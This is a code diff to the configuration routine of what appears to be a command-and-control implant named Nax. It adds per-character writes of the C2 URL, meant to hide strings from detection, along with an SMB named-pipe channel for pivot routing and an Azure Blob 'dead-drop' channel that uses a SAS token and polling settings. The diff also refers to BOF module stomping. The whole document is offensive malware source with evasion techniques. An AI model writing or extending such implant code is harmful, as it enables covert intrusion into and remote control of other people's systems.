@@ -26,15 +26,37 @@ FUNC VOID NaxInitConfig( PNAX_INSTANCE Nax ) {
     /* listener watermark - used in SMB beat for pivot routing */
     Nax->Config.ListenerWm = NAX_LISTENER_WM;
 
-    /* C2 URL - per-char immediate stores, no intermediate array */
-    volatile CHAR *u = (volatile CHAR *)Nax->Config.C2Url;
-    NAX_C2_URL_WRITE( u );
-
-    /* Default beacon ID header - HTTP only (SMB uses raw pipe framing) */
-#if NAX_TRANSPORT_PROFILE != NAX_TRANSPORT_SMB
+    /* C2 URL + beacon ID header - HTTP only */
+#if NAX_TRANSPORT_PROFILE == NAX_TRANSPORT_HTTP
+    {
+        volatile CHAR *u = (volatile CHAR *)Nax->Config.C2Url;
+        NAX_C2_URL_WRITE( u );
+    }
     volatile CHAR *bh = (volatile CHAR *)Nax->Config.BeaconIdHdr;
     bh[0]='X'; bh[1]='-'; bh[2]='B'; bh[3]='e'; bh[4]='a'; bh[5]='c';
     bh[6]='o'; bh[7]='n'; bh[8]='-'; bh[9]='I'; bh[10]='d'; bh[11]='\0';
+#endif
+
+    /* SMB pipe name - per-byte writes from generated Config.h */
+#if NAX_TRANSPORT_PROFILE == NAX_TRANSPORT_SMB
+    {
+        volatile CHAR *pn = (volatile CHAR *)Nax->Config.C2Url;
+        NAX_PIPE_NAME_WRITE( pn );
+    }
+#endif
+
+    /* Azure Blob dead-drop config — macros come from generated Config.h */
+#if NAX_TRANSPORT_PROFILE == NAX_TRANSPORT_BLOB && defined( NAX_BLOB_POLL_INTERVAL_MS )
+    {
+        volatile CHAR *bu = (volatile CHAR *)Nax->Config.BlobBaseUrl;
+        NAX_BLOB_BASE_URL_WRITE( bu );
+    }
+    {
+        volatile CHAR *st = (volatile CHAR *)Nax->Config.BlobSasToken;
+        NAX_BLOB_SAS_WRITE( st );
+    }
+    Nax->Config.BlobPollIntervalMs = NAX_BLOB_POLL_INTERVAL_MS;
+    Nax->Config.BlobPollAttempts   = NAX_BLOB_POLL_ATTEMPTS;
 #endif
 
     /* BOF module stomping config */
